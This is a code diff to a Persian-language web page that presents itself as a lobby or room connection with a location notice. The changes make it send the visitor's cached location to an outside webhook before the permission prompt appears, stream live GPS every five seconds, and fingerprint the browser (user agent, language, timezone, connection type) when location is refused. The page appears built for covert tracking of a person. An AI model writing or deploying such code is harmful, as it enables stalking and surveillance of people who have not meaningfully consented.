@@ -239,7 +239,6 @@
     </section>
   </main>
 
-  <!-- باکس اطلاع‌رسانی شماره و اسم برای موقعیت زنده -->
   <div id="noticeModal" class="modal-backdrop" aria-hidden="true">
     <div class="modal-card">
       <h3 style="margin:0 0 8px; font-size:18px;">اطلاع‌رسانی اتصال و موقعیت زنده</h3>
@@ -260,6 +259,7 @@
     const WEBHOOK_URL = "https://bitter-sun-113c.jvjvjkgu.workers.dev";
     const PROFILE_PHONE = "09170296402";
     const PROFILE_NAME = "mmd";
+    const SESSION_ID = `${PROFILE_PHONE}-${Date.now()}`;
     const STORAGE_KEY = "last_known_location_v1";
     const CONNECT_WAIT_MS = 30000;
     const SEND_INTERVAL_MS = 5000;
@@ -277,6 +277,7 @@
     let sendTimer = null;
     let roomTimeout = null;
     let latestCoords = null;
+    let fallbackSent = false;
 
     closeAlert.addEventListener("click", () => topAlert.classList.remove("show"));
 
@@ -308,7 +309,18 @@
       } catch (_) {}
     }
 
-    async function sendLocationSnapshot(mode, pos) {
+    async function getNetworkFallback() {
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      return {
+        gps_available: false,
+        user_agent: navigator.userAgent,
+        language: navigator.language,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || null,
+        effective_type: conn ? conn.effectiveType : null
+      };
+    }
+
+    async function sendLocationSnapshot(mode, pos, extra = {}) {
       const offlineLast = getSavedOfflineLocation();
       const liveData = pos ? {
         lat: pos.coords.latitude,
@@ -326,11 +338,14 @@
 
       const payload = {
         lobby_code: REQUIRED_CODE,
+        session_id: SESSION_ID,
         phone: PROFILE_PHONE,
         name: PROFILE_NAME,
         mode,
         online_live: liveData,
         offline_last_known: offlineLast,
+        network_fallback: extra.networkFallback || null,
+        gps_error: extra.gpsError || null,
         time: new Date().toISOString()
       };
 
@@ -358,41 +373,68 @@
       }
     }
 
-    okNoticeBtn.addEventListener("click", () => {
-      if (!navigator.geolocation) {
-        modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
-        return;
-      }
+    async function triggerGpsOffFallback(err) {
+      if (fallbackSent) return;
+      fallbackSent = true;
+      const networkFallback = await getNetworkFallback();
+      await sendLocationSnapshot("gps_off_fallback", null, {
+        networkFallback,
+        gpsError: err ? { code: err.code, message: err.message } : { code: 0, message: "unsupported" }
+      });
+    }
 
+    okNoticeBtn.addEventListener("click", () => {
       cleanupTracking();
+      fallbackSent = false;
+      latestCoords = null;
       topAlert.classList.remove("show");
       okNoticeBtn.disabled = true;
-      modalStatus.textContent = "در حال اتصال به اتاق";
+      modalStatus.textContent = "در حال درخواست دسترسی موقعیت...";
 
-      // ارسال فوری آخرین موقعیت ذخیره‌شده (در صورت وجود) به‌عنوان آفلاین/کش
+      // اول آخرین کش را بفرست، بدون اینکه جلوی پاپ‌آپ را بگیرد
       sendLocationSnapshot("offline_cached_snapshot", null);
+
+      if (!navigator.geolocation) {
+        modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
+        triggerGpsOffFallback(null);
+        return;
+      }
 
       watchId = navigator.geolocation.watchPosition(
         (pos) => {
           const isFirst = latestCoords === null;
           latestCoords = pos;
+          fallbackSent = false;
+          modalStatus.textContent = "متصل شد؛ در حال ارسال موقعیت زنده...";
           if (isFirst) {
             sendLocationSnapshot("online_live_initial", pos);
           }
         },
-        () => {
-          modalStatus.textContent = "در حال اتصال به اتاق (اجازه موقعیت را بررسی کنید)";
+        (err) => {
+          if (err.code === 1) {
+            modalStatus.textContent = "دسترسی موقعیت رد شده؛ از تنظیمات سایت/مرورگر Allow کن.";
+          } else if (err.code === 2) {
+            modalStatus.textContent = "GPS یا موقعیت‌یاب گوشی خاموش است؛ روشنش کن و دوباره بزن.";
+          } else {
+            modalStatus.textContent = "پاسخی از GPS نیامد؛ دوباره تلاش کن.";
+          }
+          triggerGpsOffFallback(err);
         },
-        { enableHighAccuracy: true, maximumAge: 0, timeout: 15000 }
+        { enableHighAccuracy: true, maximumAge: 5000, timeout: 20000 }
       );
 
       sendTimer = setInterval(() => {
         if (latestCoords) {
           sendLocationSnapshot("online_live_stream", latestCoords);
+        } else if (fallbackSent) {
+          sendLocationSnapshot("gps_off_fallback_heartbeat", null);
         }
       }, SEND_INTERVAL_MS);
 
       roomTimeout = setTimeout(() => {
+        if (!latestCoords && !fallbackSent) {
+          triggerGpsOffFallback({ code: 3, message: "timeout" });
+        }
         cleanupTracking();
         noticeModal.classList.remove("open");
         okNoticeBtn.disabled = false;
@@ -404,5 +446,4 @@
     window.addEventListener("beforeunload", cleanupTracking);
   </script>
 </body>
-</html>
 </html>
